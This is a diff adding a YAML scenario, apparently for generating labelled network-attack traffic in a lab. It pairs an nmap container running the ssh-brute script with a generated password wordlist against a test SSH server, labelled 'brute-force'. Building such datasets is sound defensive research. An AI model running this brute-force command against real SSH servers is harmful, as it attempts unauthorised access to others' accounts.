@@ -1,0 +1,38 @@
+type: single-target
+attacker:
+  name: nmap
+  image: instrumentisto/nmap:latest
+  atkCommand: >-
+    printf 'root\n' > /tmp/u.txt &&
+    awk -v n=43 -v k=9999 'BEGIN{for(i=1;i<=n;i++){if(i==k)print "root";else printf "pw%06d\n",i}}' > /tmp/wl.txt &&
+    nmap -p22 --script ssh-brute
+    --script-args userdb=/tmp/u.txt,passdb=/tmp/wl.txt,ssh-brute.timeout=999s,brute.threads=4,brute.delay=0,brute.firstonly=true
+    "$TARGET_IP"
+  cpuRequest: 300m
+  memRequest: 512Mi
+target:
+  name: sshd
+  image: rastasheep/ubuntu-sshd:18.04
+  cpuRequest: 200m
+  memRequest: 256Mi
+  startupProbe:
+    tcpSocket:
+      port: 22
+    initialDelaySeconds: 3
+    periodSeconds: 3
+    failureThreshold: 20
+network:
+  bandwidth: 100mbit
+  queueSize: 100ms
+  limit: 10000
+  delay: 0ms
+  jitter: 0ms
+  distribution: normal
+  loss: 0%
+  corrupt: 0%
+  duplicate: 0%
+  seed: "0"
+labels:
+  label: 1
+  category: "brute-force"
+  subcategory: "ssh-nmap-nse"
